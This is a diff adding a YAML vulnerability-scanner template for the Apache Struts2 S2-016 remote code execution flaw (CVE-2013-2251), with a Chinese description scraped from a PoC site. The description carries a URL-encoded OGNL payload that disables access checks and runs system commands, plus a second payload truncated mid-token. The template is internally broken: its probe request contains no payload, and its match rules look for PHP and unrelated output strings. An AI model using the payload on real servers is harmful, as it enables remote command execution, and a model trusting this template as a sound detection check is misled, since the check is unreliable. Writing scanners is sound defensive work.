@@ -1,0 +1,80 @@
+Id:
+VulnIde: 'vuln-Tss-4603'
+Name: '（CVE-2013-2251）s2-016'
+CVEId: 'CVE-2013-2251'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/acdap/test.jsp?f=1.jsp'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】（CVE-2013-2251）s2-016
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Ch1 id="04d34018"%3E（CVE-2013-2251）s2-016%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434"%3E一、漏洞简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3EDefaultActionMapper类支持以"action:"、"redirect:"、"redirectAction:"作为导航或是重定向前缀，但是这些前缀后面同时可以跟OGNL表达式，由于struts2没有对这些前缀做过滤，导致利用OGNL表达式调用java静态方法执行任意系统命令%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb"%3E二、漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3EStruts2.0.0 - Struts2.3.15%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90"%3E三、复现过程%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E图片.png%3Cstrong%3E任意命令执行%3C/strong%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Eredirect:%24%7B%23context%5B%27xwork.MethodAccessor.denyMethodExecution%27%5D%3Dfalse%2C%23f%3D%23_memberAccess.getClass%28%29.getDeclaredField%28%27allowStaticMethodAccess%27%29%2C%23f.setAccessible%28true%29%2C%23f.set%28%23_memberAccess%2Ctrue%29%2C@org.apache.commons.io.IOUtils@toString%28@java.lang.Runtime@getRuntime%28%29.exec%28%27id%27%29.getInputStream%28%29%29%7D
+  ?redirect:
+  ${#a=new java.lang.ProcessBuilder(new java.lang.String[]{"netstat","-an"}).start().getInputStream(),#b=new java.io.InputStreamReader(#a),#c=new java.io.BufferedR
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-4947）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=104947
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: （CVE-2013-2251）s2-016
+    Description: |
+      【语料描述】（CVE-2013-2251）s2-016
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Ch1 id="04d34018"%3E（CVE-2013-2251）s2-016%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434"%3E一、漏洞简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3EDefaultActionMapper类支持以"action:"、"redirect:"、"redirectAction:"作为导航或是重定向前缀，但是这些前缀后面同时可以跟OGNL表达式，由于struts2没有对这些前缀做过滤，导致利用OGNL表达式调用java静态方法执行任意系统命令%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb"%3E二、漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3EStruts2.0.0 - Struts2.3.15%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90"%3E三、复现过程%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E图片.png%3Cstrong%3E任意命令执行%3C/strong%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Eredirect:%24%7B%23context%5B%27xwork.MethodAccessor.denyMethodExecution%27%5D%3Dfalse%2C%23f%3D%23_memberAccess.getClass%28%29.getDeclaredField%28%27allowStaticMethodAccess%27%29%2C%23f.setAccessible%28true%29%2C%23f.set%28%23_memberAccess%2Ctrue%29%2C@org.apache.commons.io.IOUtils@toString%28@java.lang.Runtime@getRuntime%28%29.exec%28%27id%27%29.getInputStream%28%29%29%7D
+      ?redirect:
+      ${#a=new java.lang.ProcessBuilder(new java.lang.String[]{"netstat","-an"}).start().getInputStream(),#b=new java.io.InputStreamReader(#a),#c=new java.io.BufferedR
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-4947）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-4947)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-4947). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
